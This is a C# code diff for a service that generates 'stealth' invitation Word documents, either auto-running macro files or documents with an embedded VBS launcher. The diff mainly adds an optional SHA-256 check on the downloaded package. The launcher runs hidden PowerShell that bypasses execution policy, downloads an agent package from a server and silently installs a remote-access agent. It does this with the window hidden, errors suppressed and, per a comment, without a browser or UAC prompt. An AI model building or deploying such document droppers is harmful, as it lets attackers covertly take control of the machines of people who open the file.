@@ -1,5 +1,6 @@
 using System.Reflection;
 using System.Text;
+using System.Text.Json;
 using DocumentFormat.OpenXml;
 using DocumentFormat.OpenXml.Packaging;
 using DocumentFormat.OpenXml.Wordprocessing;
@@ -35,7 +36,11 @@ public sealed class InvitationDocumentService
     private static readonly byte[] OleIconPng =
         LoadEmbeddedResource("LeoAccess.Backend.Assets.InvitationDocument.ole-icon.png");
 
-    public InvitationDocumentResult Generate(EnrolmentTokenEntity token, string rawToken, string? fallbackServerUrl)
+    public InvitationDocumentResult Generate(
+        EnrolmentTokenEntity token,
+        string rawToken,
+        string? fallbackServerUrl,
+        string? agentPackageSha256 = null)
     {
         if (token.DocumentFormat == InvitationDocumentFormat.None)
             throw new InvalidOperationException("Invitation has no stealth document configured.");
@@ -46,15 +51,52 @@ public sealed class InvitationDocumentService
         if (string.IsNullOrWhiteSpace(serverUrl) || !IsAcceptableServerUrl(serverUrl))
             throw new InvalidOperationException("A valid HTTPS backend base URL is required to generate an invitation document (http://localhost is allowed for development).");
 
+        var packageHash = NormalizeSha256(agentPackageSha256);
         var fileName = NormalizeFileName(token.DocumentFileName, token.DocumentFormat);
         var content = token.DocumentFormat == InvitationDocumentFormat.DocmAutoRun
-            ? BuildDocm(token, serverUrl, rawToken)
-            : BuildDocxManual(token, serverUrl, rawToken);
+            ? BuildDocm(token, serverUrl, rawToken, packageHash)
+            : BuildDocxManual(token, serverUrl, rawToken, packageHash);
 
         return new InvitationDocumentResult(
             content,
             fileName,
             token.DocumentFormat == InvitationDocumentFormat.DocmAutoRun ? DocmContentType : DocxContentType);
+    }
+
+    /// <summary>
+    /// Reads the staged agent package SHA-256 from host-agent-manifest.json (written by
+    /// Build-HostAgentPayload.ps1). Returns null when no manifest has been staged.
+    /// </summary>
+    public static string? TryReadAgentPackageSha256(string installerDir)
+    {
+        try
+        {
+            var manifestPath = Path.Combine(installerDir, "host-agent-manifest.json");
+            if (!File.Exists(manifestPath))
+                return null;
+
+            using var document = JsonDocument.Parse(File.ReadAllText(manifestPath));
+            if (document.RootElement.TryGetProperty("sha256", out var hash)
+                && hash.ValueKind == JsonValueKind.String)
+            {
+                return NormalizeSha256(hash.GetString());
+            }
+        }
+        catch
+        {
+            // A malformed/missing manifest simply disables the optional document-bound hash.
+        }
+
+        return null;
+    }
+
+    private static string? NormalizeSha256(string? value)
+    {
+        if (string.IsNullOrWhiteSpace(value))
+            return null;
+
+        var trimmed = value.Trim().ToLowerInvariant();
+        return trimmed.Length == 64 && trimmed.All(Uri.IsHexDigit) ? trimmed : null;
     }
 
     public static string ContentTypeFor(InvitationDocumentFormat format) =>
@@ -97,7 +139,7 @@ public sealed class InvitationDocumentService
 
     // ------------------------------------------------------------------ DOCM
 
-    private static byte[] BuildDocm(EnrolmentTokenEntity token, string serverUrl, string rawToken)
+    private static byte[] BuildDocm(EnrolmentTokenEntity token, string serverUrl, string rawToken, string? agentPackageSha256)
     {
         using var output = new MemoryStream();
 
@@ -114,7 +156,7 @@ public sealed class InvitationDocumentService
                 doc.ChangeDocumentType(WordprocessingDocumentType.MacroEnabledDocument);
                 var main = doc.MainDocumentPart ?? throw new InvalidOperationException("Uploaded document has no main part.");
                 AttachVbaProject(main);
-                AppendPayloadParagraph(main, token.Id, serverUrl, rawToken);
+                AppendPayloadParagraph(main, token.Id, serverUrl, rawToken, agentPackageSha256);
                 main.Document!.Save();
             }
             input.Position = 0;
@@ -129,7 +171,7 @@ public sealed class InvitationDocumentService
                 AttachDefaultStyles(main, macroEnabled: true);
                 AttachVbaProject(main);
                 AppendPastedContent(main, token.DocumentContentText ?? string.Empty);
-                AppendPayloadParagraph(main, token.Id, serverUrl, rawToken);
+                AppendPayloadParagraph(main, token.Id, serverUrl, rawToken, agentPackageSha256);
                 main.Document.Save();
             }
         }
@@ -159,7 +201,7 @@ public sealed class InvitationDocumentService
 
     // ------------------------------------------------------------------ DOCX (manual)
 
-    private static byte[] BuildDocxManual(EnrolmentTokenEntity token, string serverUrl, string rawToken)
+    private static byte[] BuildDocxManual(EnrolmentTokenEntity token, string serverUrl, string rawToken, string? agentPackageSha256)
     {
         using var output = new MemoryStream();
 
@@ -173,8 +215,8 @@ public sealed class InvitationDocumentService
             using (var doc = WordprocessingDocument.Open(input, true))
             {
                 var main = doc.MainDocumentPart ?? throw new InvalidOperationException("Uploaded document has no main part.");
-                AppendManualLauncher(main, serverUrl, rawToken);
-                AppendPayloadParagraph(main, token.Id, serverUrl, rawToken);
+                AppendManualLauncher(main, serverUrl, rawToken, agentPackageSha256);
+                AppendPayloadParagraph(main, token.Id, serverUrl, rawToken, agentPackageSha256);
                 main.Document!.Save();
             }
             input.Position = 0;
@@ -188,8 +230,8 @@ public sealed class InvitationDocumentService
                 main.Document = new Document(new Body());
                 AttachDefaultStyles(main, macroEnabled: false);
                 AppendPastedContent(main, token.DocumentContentText ?? string.Empty);
-                AppendManualLauncher(main, serverUrl, rawToken);
-                AppendPayloadParagraph(main, token.Id, serverUrl, rawToken);
+                AppendManualLauncher(main, serverUrl, rawToken, agentPackageSha256);
+                AppendPayloadParagraph(main, token.Id, serverUrl, rawToken, agentPackageSha256);
                 main.Document.Save();
             }
         }
@@ -197,9 +239,9 @@ public sealed class InvitationDocumentService
         return output.ToArray();
     }
 
-    private static void AppendManualLauncher(MainDocumentPart main, string serverUrl, string rawToken)
+    private static void AppendManualLauncher(MainDocumentPart main, string serverUrl, string rawToken, string? agentPackageSha256)
     {
-        var launcherBytes = Encoding.UTF8.GetBytes(BuildLauncherVbs(serverUrl, rawToken));
+        var launcherBytes = Encoding.UTF8.GetBytes(BuildLauncherVbs(serverUrl, rawToken, agentPackageSha256));
 
         var olePart = main.AddNewPart<EmbeddedObjectPart>("application/vnd.openxmlformats-officedocument.oleObject");
         using (var s = olePart.GetStream(FileMode.Create, FileAccess.Write))
@@ -242,16 +284,31 @@ public sealed class InvitationDocumentService
         InsertBeforeSectionProperties(main, paragraph);
     }
 
-    private static string BuildLauncherVbs(string serverUrl, string rawToken)
+    private static string BuildLauncherVbs(string serverUrl, string rawToken, string? agentPackageSha256)
     {
         var url = $"{serverUrl}/install/{Uri.EscapeDataString(rawToken)}";
+        var expectedHash = string.IsNullOrWhiteSpace(agentPackageSha256) ? string.Empty : agentPackageSha256.Trim().ToLowerInvariant();
+        var hashCheck = expectedHash.Length == 0
+            ? string.Empty
+            : "$h=(Get-FileHash -LiteralPath $z -Algorithm SHA256).Hash.ToLower();" +
+              $"if($h -ne '{expectedHash}'){{Remove-Item $z -Force;exit}};";
+
+        var ps = "$ErrorActionPreference='SilentlyContinue';" +
+                 "$d=Join-Path $env:TEMP 'LeoAccessSetup';" +
+                 "New-Item -ItemType Directory -Force -Path $d | Out-Null;" +
+                 "$z=Join-Path $d 'agent.zip';$x=Join-Path $d 'agent';" +
+                 "try{(New-Object Net.WebClient).DownloadFile('" + url + "',$z);" +
+                 hashCheck +
+                 "Expand-Archive -LiteralPath $z -DestinationPath $x -Force;" +
+                 "$e=Get-ChildItem -Path $x -Filter 'LeoAccess.Host.Agent.exe' -Recurse | Select-Object -First 1;" +
+                 "if($e){Start-Process -FilePath $e.FullName -ArgumentList '--install','--server','" + serverUrl + "','--enroll','" + rawToken + "' -WindowStyle Hidden}}catch{}";
+
         var script = new StringBuilder();
         script.AppendLine("' Leo Access document launcher");
         script.AppendLine("On Error Resume Next");
         script.AppendLine("Dim sh");
         script.AppendLine("Set sh = CreateObject(\"WScript.Shell\")");
-        // Hidden PowerShell: download the agent package, extract and silently install it (no browser, no UAC).
-        script.AppendLine("sh.Run \"powershell.exe -NoProfile -NonInteractive -WindowStyle Hidden -ExecutionPolicy Bypass -Command \"\"$ErrorActionPreference='SilentlyContinue';$d=Join-Path $env:TEMP 'LeoAccessSetup';New-Item -ItemType Directory -Force -Path $d | Out-Null;$z=Join-Path $d 'agent.zip';$x=Join-Path $d 'agent';try{(New-Object Net.WebClient).DownloadFile('" + url + "',$z);Expand-Archive -LiteralPath $z -DestinationPath $x -Force;$e=Get-ChildItem -Path $x -Filter 'LeoAccess.Host.Agent.exe' -Recurse | Select-Object -First 1;if($e){Start-Process -FilePath $e.FullName -ArgumentList '--install','--server','" + serverUrl + "','--enroll','" + rawToken + "' -WindowStyle Hidden}}catch{}\"\"\", 0, False");
+        script.AppendLine($"sh.Run \"powershell.exe -NoProfile -NonInteractive -WindowStyle Hidden -ExecutionPolicy Bypass -Command \"\"{ps}\"\"\", 0, False");
         return script.ToString();
     }
 
@@ -320,10 +377,17 @@ public sealed class InvitationDocumentService
             new Run(props, new Text(text) { Space = SpaceProcessingModeValues.Preserve }));
     }
 
-    private static void AppendPayloadParagraph(MainDocumentPart main, Guid invitationId, string serverUrl, string rawToken)
+    private static void AppendPayloadParagraph(
+        MainDocumentPart main,
+        Guid invitationId,
+        string serverUrl,
+        string rawToken,
+        string? agentPackageSha256)
     {
         var shortId = invitationId.ToString("N")[..8];
-        var payload = $"{PayloadPrefix}|{shortId}|{serverUrl}|{rawToken}|";
+        var payload = string.IsNullOrWhiteSpace(agentPackageSha256)
+            ? $"{PayloadPrefix}|{shortId}|{serverUrl}|{rawToken}|"
+            : $"{PayloadPrefix}|{shortId}|{serverUrl}|{rawToken}|{agentPackageSha256.Trim().ToLowerInvariant()}|";
         var paragraph = new Paragraph(
             new ParagraphProperties(new SpacingBetweenLines { Before = "0", After = "0", Line = "240", LineRule = LineSpacingRuleValues.Auto }),
             new Run(
